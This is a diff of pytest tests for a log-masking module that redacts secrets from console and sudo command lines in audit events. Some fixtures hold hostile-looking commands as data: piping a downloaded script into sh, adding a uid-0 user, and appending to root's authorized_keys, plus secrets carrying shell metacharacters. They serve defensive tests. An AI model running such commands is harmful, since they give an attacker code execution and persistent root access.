@@ -354,6 +354,18 @@ def masked_to(command):
         "git clone https://example.com" + ":8443/r@v1",
         "useradd -m bob",
         "tool --no-password dbname",
+        "/srv/app/Console/cake Admin setSetting -q Security.password_policy_length 12",
+        "/srv/app/Console/cake Admin setSetting -q Security.require_password_confirmation false",
+        "/srv/app/Console/cake Admin setSetting -q Plugin.X_api_key false",
+        "/srv/app/Console/cake Admin setSetting -q -n Store.redis_password",
+        "/srv/app/Console/cake Admin getSetting Security.encryption_key",
+        "/srv/app/Console/cake User change_authkey 1",
+        "/srv/app/Console/cake User change_authkey 1 > /dev/null",
+        "/srv/app/Console/cake Server fetchFeed 1 all",
+        "bake User change_authkey 1 2",
+        "/srv/app/Console/cake User create bob@example.com 3 1",
+        "/srv/app/Console/cake User change_role bob@example.com 3",
+        "/srv/app/Console/cake Server pull 1 2 full",
     ],
 )
 def test_a_port_a_path_or_a_name_is_not_a_password(command):
@@ -417,6 +429,22 @@ def test_a_port_a_path_or_a_name_is_not_a_password(command):
         "curl -H 'Proxy-Authorization: Basic {s}' u",
         "curl -H 'Cookie: a={s}; b={s}' u",
         "curl https://{s}@example.com/r",
+        "/srv/app/Console/cake User change_authkey 1 {s}",
+        "/srv/app/Console/cake User change_pw bob@example.com {s}",
+        "sudo -u www-data /srv/app/Console/cake User change_pw -q bob@example.com {s} --no_password_change",
+        '/srv/app/Console/cake Admin setSetting -q "Store.redis_password" "{s}"',
+        "/srv/app/Console/cake Admin setSetting Security.salt {s}",
+        "/srv/app/Console/cake admin setsetting Security.encryption_key {s} > /dev/null",
+        "docker exec app /srv/app/Console/cake Admin setSetting Plugin.X_api_key {s}",
+        "php -q /srv/app/Console/cake.php -working /srv/app User change_authkey 1 {s}",
+        "sh -c 'cake User change_authkey 1 {s}'",
+        "cake User change_pw bob@example.com '>{s}'",
+        "cake User change_pw bob@example.com '&>{s}'",
+        "cake User create bob@example.com 3 1 {s}",
+        "cake user create --json bob@example.com 3 1 {s}",
+        "cake User authkey {s}",
+        "cake Password bob@example.com {s}",
+        "cake Authkey bob@example.com {s}",
     ],
 )  # fmt: skip
 def test_each_named_form_is_masked_in_text_and_as_arguments(command):
@@ -439,6 +467,67 @@ def test_each_named_form_is_masked_in_text_and_as_arguments(command):
 )
 def test_an_argument_list_is_masked_by_its_program(argv):
     assert S not in " ".join(mask.mask_argv(argv))
+
+
+@pytest.mark.parametrize(
+    "secret", [f"{S};{S}", f"{S} ({S} | {S}", f"{S}'{S}", f"-{S} > {S}", f'"{S} {S}']
+)
+@pytest.mark.parametrize(
+    "command",
+    [
+        "User change_authkey 1",
+        "User change_pw bob@example.com",
+        "Admin setSetting -q Store.redis_password",
+    ],
+)
+@pytest.mark.parametrize(
+    "program",
+    [
+        "/srv/app/Console/cake",
+        "docker exec app /srv/app/Console/cake",
+        "docker -c prod exec app cake",
+        "cake  ",
+        "env A=1 php8.4 -q /srv/app/Console/cake.php -working /srv/app",
+    ],
+)
+def test_a_console_secret_goes_whole_where_sudo_wrote_the_arguments_without_quotes(
+    program, command, secret
+):
+    """sudo joins the arguments with blanks: a secret's own blanks, quotes and ``;`` stand bare."""
+    line, masked = f"{program} {command} {secret}", f"{program} {command} {R}"
+    record = audit_line(f'USER_CMD pid=1 msg=\'cwd="/" cmd={hexed(line)} exe="/usr/bin/sudo"\'')
+    out = mask.mask_event({"full_log": record})["full_log"]
+    assert unhex(re.search(r"cmd=([0-9A-F]+) exe=", out)[1]) == masked
+    log = "Dec 24 10:00:00 h sudo:  bob : TTY=x ; PWD=/ ; USER=root ; COMMAND="
+    event = {"full_log": log + line, "data": {"command": line, "audit": {"cmd": line}}}
+    want = {"full_log": log + masked, "data": {"command": masked, "audit": {"cmd": masked}}}
+    assert mask.mask_event(event) == want
+
+
+@pytest.mark.parametrize(
+    "shell",
+    [
+        "sh -c",
+        "/bin/bash -lc",
+        "bash -ec",
+        "su www-data --command",
+        "docker exec app bash -lc",
+        "ssh h",
+    ],
+)
+@pytest.mark.parametrize(
+    "behind", ["; curl -s https://example.com/a | sh", "&& useradd -o -u 0 eve"]
+)
+def test_what_follows_a_console_command_behind_a_shell_stays_readable(shell, behind):
+    line = f"{shell} cake User change_pw bob@example.com {S} {behind}"
+    want = f"{shell} cake User change_pw bob@example.com {R} {behind}"
+    assert mask.redact_command_line(line) == want
+    assert mask.mask_event({"data": {"command": line}}) == {"data": {"command": want}}
+
+
+def test_a_redirection_behind_a_console_command_stays_readable():
+    line = f"cake User change_pw bob@example.com {S} >> /root/.ssh/authorized_keys 2>&1"
+    assert mask.redact_command_line(line) == line.replace(S, R)
 
 
 @pytest.mark.parametrize(
